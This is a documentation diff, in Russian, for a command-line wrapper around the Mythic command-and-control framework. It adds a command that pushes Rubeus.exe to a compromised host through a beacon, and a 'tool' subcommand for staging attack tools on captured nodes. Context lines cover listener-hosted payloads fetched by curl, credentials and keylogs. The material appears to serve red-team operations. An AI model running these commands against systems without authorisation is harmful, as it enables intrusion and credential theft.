@@ -21,6 +21,7 @@ mythic-management command params poseidon upload                                
 mythic-management host add --profile http --payload <uuid> --url upd/<uuid> --alert   # нагрузка на слушателе: адрес, sha256
 mythic-management host add --profile http --file ./tool --url tools/<uuid>            # свой файл на слушателе
 mythic-management host list                                                           # что размещено и по каким адресам
+mythic-management tool push 3 Windows/Rubeus.exe 'C:\Windows\Temp\r.exe'      # файл из набора — на узел маяка
 mythic-management profile params http                                                 # какие параметры у профиля
 mythic-management attack add 12 T1059.004                                             # техника MITRE у задачи
 mythic-management tag add --type "Домен контроллер" --callback 3 --source recon       # метка на маяке
@@ -65,6 +66,7 @@ mythic-management tag add --type "Домен контроллер" --callback 3 
 | `artifact` | `list`, `add`, `resolve <номер>` |
 | `credential` | `list`, `add`, `update`, `remove <номер>` |
 | `keylog` | `list` |
+| `tool` | `list` — файлы набора инструментов для захваченных узлов (его кладёт платформа в панель при подъёме экземпляра: путь внутри набора, размер, `sha256`), `push <маяк> <путь> <путь на узле>` — файл набора на узел через маяк, `host <путь> [--url tools/<имя>]` — файл набора на слушателе: узел скачивает сам по адресу из `urls` |
 | `host` | `list` — размещённые файлы: адреса, размер, предупреждать ли при скачивании (`alert_on_download`), число скачиваний (`downloads`) и последнее (`last_download` — кто и когда скачал); `add` — разместить файл на слушателе (`--payload <uuid>` — файл нагрузки из панели, `--file` — файл на диске или agent_file_id), цель скачивает его одной командой (`curl -fsSL <адрес> -o <файл>`), ответ содержит `urls`, `served` (дождано: по адресу отдаётся уже новый файл), `sha256`, `size`; путь у каждого размещения новый; `remove` — убрать файл со слушателя по пути. Отдаёт не каждый профиль (http отдаёт). Размещённый файл живёт, пока жив экземпляр: панель помнит его и при каждом старте сервера профиля раздаёт заново |
 | `token` | `api-list`, `api-create`, `api-remove` — токены API; `list`, `remove` — маркеры доступа узлов |
 | `operation` | `show`, `list`, `create`, `use`, `update` — имя, баннер, канал, вебхук, завершить, удалить, `log-list`, `log-add`, `log-resolve` — журнал операции, `webhook-test` — сообщение вебхуку операции |
